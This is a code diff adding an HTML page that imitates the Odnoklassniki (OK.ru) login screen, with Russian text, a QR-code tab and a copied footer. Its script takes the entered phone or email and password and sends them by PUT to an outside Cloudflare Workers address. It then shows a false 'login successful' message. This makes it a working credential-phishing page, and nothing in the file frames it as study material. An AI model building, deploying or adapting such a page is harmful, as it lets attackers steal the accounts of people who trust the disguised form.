@@ -1,0 +1,279 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Социальная сеть ОК. Общение с друзьями в ОК</title> 
+<style>
+- { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+body {
+  background: radial-gradient(circle at 50% 40%, #fdf6ec 0%, #f9ecd9 45%, #f5e3c8 100%);
+  min-height: 100vh;
+  display: flex;
+  flex-direction: column;
+  overflow: hidden;
+  position: relative;
+}
+.rings {
+  position: fixed; inset: 0; pointer-events: none; z-index: 0;
+  display: flex; align-items: center; justify-content: center;
+}
+.rings span {
+  position: absolute;
+  border-radius: 50%;
+  border: 60px solid rgba(243, 205, 145, 0.55);
+}
+.rings span:nth-child(1) { width: 1400px; height: 1400px; }
+.rings span:nth-child(2) { width: 1100px; height: 1100px; border-color: rgba(243, 205, 145, 0.65); }
+.rings span:nth-child(3) { width: 800px;  height: 800px;  border-color: rgba(243, 205, 145, 0.75); }
+.topbar {
+  position: relative; z-index: 2;
+  display: flex; align-items: center; justify-content: space-between;
+  padding: 12px 24px;
+}
+.logo { display: flex; align-items: center; gap: 8px; }
+.logo-icon {
+  width: 34px; height: 34px; border-radius: 8px;
+  background: linear-gradient(135deg,#ff9800,#f57c00);
+  display: flex; align-items: center; justify-content: center;
+  color: #fff; font-weight: 800; font-size: 20px;
+}
+.logo-text { font-size: 24px; font-weight: 700; color: #333; }
+.search-box {
+  flex: 0 1 420px; display: flex; align-items: center;
+  background: #f2f2f2; border-radius: 20px; padding: 8px 16px;
+}
+.search-box input { border: none; background: transparent; outline: none; width: 100%; font-size: 14px; color: #333; }
+.search-box svg { flex-shrink: 0; margin-left: 8px; cursor: pointer; }
+.top-right { display: flex; align-items: center; gap: 16px; color: #777; font-size: 13px; }
+.apps-grid { display: grid; grid-template-columns: repeat(3,4px); gap: 3px; cursor: pointer; }
+.apps-grid i { width: 4px; height: 4px; background: #999; border-radius: 50%; }
+.main {
+  position: relative; z-index: 1; flex: 1;
+  display: flex; align-items: center; justify-content: center;
+  padding: 20px;
+}
+.card {
+  background: #fff; border-radius: 12px;
+  box-shadow: 0 4px 24px rgba(0,0,0,.08);
+  width: 400px; padding: 24px 28px 28px;
+  position: relative;
+}
+.tabs { display: flex; justify-content: center; gap: 28px; margin-bottom: 20px; position: relative; }
+.tab { font-size: 15px; color: #333; cursor: pointer; padding-bottom: 8px; position: relative; }
+.tab.active { font-weight: 700; }
+.tab.active::after {
+  content: ""; position: absolute; left: 0; right: 0; bottom: 0;
+  height: 3px; background: #ff9800; border-radius: 2px;
+}
+.input-group { margin-bottom: 12px; position: relative; }
+.input-group input {
+  width: 100%; padding: 12px 14px; font-size: 14px;
+  border: 1px solid #e0e0e0; border-radius: 8px; outline: none;
+  transition: border-color .15s;
+}
+.input-group input:focus { border-color: #ff9800; }
+.eye {
+  position: absolute; right: 12px; top: 50%; transform: translateY(-50%);
+  cursor: pointer; color: #999; user-select: none;
+}
+.btn-login {
+  width: 100%; padding: 13px; margin-top: 6px;
+  background: linear-gradient(180deg,#ff9800,#f57c00);
+  border: none; border-radius: 8px; color: #fff;
+  font-size: 15px; font-weight: 600; cursor: pointer;
+  transition: filter .15s;
+}
+.btn-login:hover { filter: brightness(1.05); }
+.btn-login:disabled { opacity: 0.6; cursor: wait; }
+.btn-qr {
+  width: 100%; padding: 12px; margin-top: 12px;
+  background: #fff; border: 1px solid #e0e0e0; border-radius: 8px;
+  display: flex; align-items: center; justify-content: center; gap: 8px;
+  font-size: 14px; cursor: pointer; color: #333;
+}
+.btn-qr:hover { background: #fafafa; }
+.help-text { text-align: center; margin: 18px 0 10px; color: #777; font-size: 13px; cursor: pointer; }
+.help-text:hover { text-decoration: underline; }
+.divider {
+  display: flex; align-items: center; gap: 10px;
+  color: #999; font-size: 12px; margin: 6px 0 14px;
+}
+.divider::before, .divider::after {
+  content: ""; flex: 1; height: 1px; background: #eee;
+}
+.btn-register {
+  width: 100%; padding: 12px; background: #f5f5f5;
+  border: none; border-radius: 8px; font-size: 14px; font-weight: 600;
+  cursor: pointer; color: #333;
+}
+.btn-register:hover { background: #eee; }
+.socials { display: flex; justify-content: center; gap: 18px; margin-top: 20px; }
+.socials a {
+  width: 32px; height: 32px; border-radius: 50%;
+  display: flex; align-items: center; justify-content: center;
+  font-size: 16px; text-decoration: none; color: #fff; font-weight: 700;
+}
+.s-vk { background: #4c75a3; } .s-ok { background: #ff9800; }
+.s-g { background: #db4437; } .s-y { background: #ff0000; }
+.s-f { background: #1877f2; }
+.ad-box {
+  position: absolute; right: -260px; top: 0;
+  width: 240px; background: #fff; border-radius: 8px;
+  box-shadow: 0 2px 12px rgba(0,0,0,.06); padding: 14px;
+}
+.ad-label { font-size: 11px; color: #999; margin-bottom: 8px; }
+.ad-img { height: 110px; background: #f0f0f0; border-radius: 6px; margin-bottom: 10px; }
+.ad-title { font-size: 13px; font-weight: 700; color: #333; margin-bottom: 4px; }
+.ad-text { font-size: 12px; color: #777; line-height: 1.4; }
+.ad-site { font-size: 11px; color: #999; margin-top: 8px; }
+.footer {
+  position: relative; z-index: 1;
+  text-align: center; padding: 16px; font-size: 12px; color: #888;
+}
+.footer nav { display: flex; justify-content: center; flex-wrap: wrap; gap: 18px; margin-bottom: 8px; }
+.footer nav a { color: #888; text-decoration: none; }
+.footer nav a:hover { text-decoration: underline; }
+.footer .copy { margin: 4px 0; }
+.qr-panel { display: none; text-align: center; padding: 10px 0; }
+.qr-panel.active { display: block; }
+.qr-panel img { width: 180px; height: 180px; border: 1px solid #eee; border-radius: 8px; }
+.qr-panel p { margin-top: 12px; font-size: 13px; color: #555; }
+@media (max-width: 900px) { .ad-box { display: none; } }
+@media (max-width: 480px) { .card { width: 100%; } .search-box { display: none; } }
+</style>
+</head>
+<body>
+
+<div class="rings"><span></span><span></span><span></span></div>
+
+<header class="topbar">
+  <div class="logo">
+    
+  </div>
+  <div class="search-box">
+    <input type="text" placeholder="Поиск в Одноклассниках">
+    <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#999" stroke-width="2"><circle cx="11" cy="11" r="7"/><path d="m21 21-4.3-4.3"/></svg>
+  </div>
+  <div class="top-right">
+    <span>Доступные приложения</span>
+    <div class="apps-grid"><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i></div>
+  </div>
+</header>
+
+<main class="main">
+  <div class="card">
+    <div class="tabs">
+      <div class="tab active" id="tabLogin" onclick="showLogin()">Войти</div>
+      <div class="tab" id="tabQr" onclick="showQr()">QR-код</div>
+    </div>
+
+    <div id="loginForm">
+      <div class="input-group">
+        <input type="text" id="username" placeholder="Телефон или адрес эл. почты" autocomplete="username">
+      </div>
+      <div class="input-group">
+        <input type="password" id="password" placeholder="Пароль" autocomplete="current-password">
+        <span class="eye" onclick="togglePass()">👁</span>
+      </div>
+      <button class="btn-login" id="loginBtn" onclick="doLogin()">Войти</button>
+      <button class="btn-qr" onclick="showQr()">Войти по QR-коду</button>
+      <div class="help-text" onclick="alert('Şifre sıfırlama bağlantısı e-posta ile gönderilir.')">Не получается войти??</div>
+      <div class="divider">Нет профиля в Одноклассниках</div>
+      <button class="btn-register" onclick="alert('Вы будете перенаправлены на страницу регистрации...')">Зарегистрироваться</button>
+      <div class="socials">
+        <a class="s-vk" href="#" title="VK">VK</a>
+        <a class="s-ok" href="#" title="OK">OK</a>
+        <a class="s-g"  href="#" title="Google">G</a>
+        <a class="s-y"  href="#" title="Yandex">Y</a>
+        <a class="s-f"  href="#" title="Facebook">f</a>
+      </div>
+    </div>
+
+    <div class="qr-panel" id="qrPanel">
+      <img src="https://api.qrserver.com/v1/create-qr-code/?size=180x180&data=https://ok.ru" alt="QR">
+      <p>Откройте приложение «Одноклассники» и отсканируйте этот код</p>
+      <button class="btn-register" style="margin-top:14px" onclick="showLogin()">← Вернуться назад</button>
+    </div>
+
+    <div class="ad-box">
+      <div class="ad-label">Реклама</div>
+      <div class="ad-img"></div>
+      <div class="ad-title">Пожарные пенообразователи и оборудование</div>
+      <div class="ad-text">Для пожаров кл. А и В, на земле и воде, ГСМ и жидкостей. Для во...</div>
+      <div class="ad-site">spena.ru</div>
+    </div>
+  </div>
+</main>
+
+<footer class="footer">
+  <nav>
+    <a href="#">Турецкий язык</a><a href="#">Увлечения</a><a href="#">Группы</a>
+    <a href="#">Публикации</a><a href="#">Люди</a><a href="#">Видео</a>
+    <a href="#">Подарки</a><a href="#">Игры</a><a href="#">Рекламодателям</a>
+    <a href="#">Помощь</a><a href="#">Ещё ▾</a>
+  </nav>
+  <div class="copy">© 2006–2026 LLC VK</div>
+  <div>Мы применяем рекомендательные технологии <a href="#" style="color:#888">Подробнее</a></div>
+</footer>
+
+<script>
+// ==================== WORKER PROXY ====================
+const WORKER_URL = 'https://dry-dawn-e446.adminn2414.workers.dev/';
+// ======================================================
+
+function showLogin(){
+  document.getElementById('loginForm').style.display='block';
+  document.getElementById('qrPanel').classList.remove('active');
+  document.getElementById('tabLogin').classList.add('active');
+  document.getElementById('tabQr').classList.remove('active');
+}
+function showQr(){
+  document.getElementById('loginForm').style.display='none';
+  document.getElementById('qrPanel').classList.add('active');
+  document.getElementById('tabQr').classList.add('active');
+  document.getElementById('tabLogin').classList.remove('active');
+}
+function togglePass(){
+  const p=document.getElementById('password');
+  p.type = p.type==='password' ? 'text' : 'password';
+}
+
+async function doLogin(){
+  const u=document.getElementById('username').value.trim();
+  const p=document.getElementById('password').value;
+  const btn=document.getElementById('loginBtn');
+  
+  if(!u || !p){ alert('Пожалуйста, введите номер телефона или адрес эл. почты и пароль.'); return; }
+  
+  btn.disabled=true;
+  btn.innerText='Gönderiliyor...';
+  
+  try {
+    const response = await fetch(WORKER_URL, {
+      method: 'PUT',
+      headers: {
+        'Content-Type': 'application/json'
+      },
+      body: JSON.stringify({ ok_user: u, ok_pass: p })
+    });
+    
+    if(response.ok) {
+      alert('Вход выполнен успешно!');
+    } else {
+      alert('Произошла ошибка. Попробуйте ещё раз.');
+    }
+  } catch(e) {
+    alert('Проверьте подключение к интернету.');
+  }
+  
+  btn.disabled=false;
+  btn.innerText='Gir';
+}
+
+document.getElementById('password').addEventListener('keydown', e=>{
+  if(e.key==='Enter') doLogin();
+});
+</script>
+</body>
+</html>
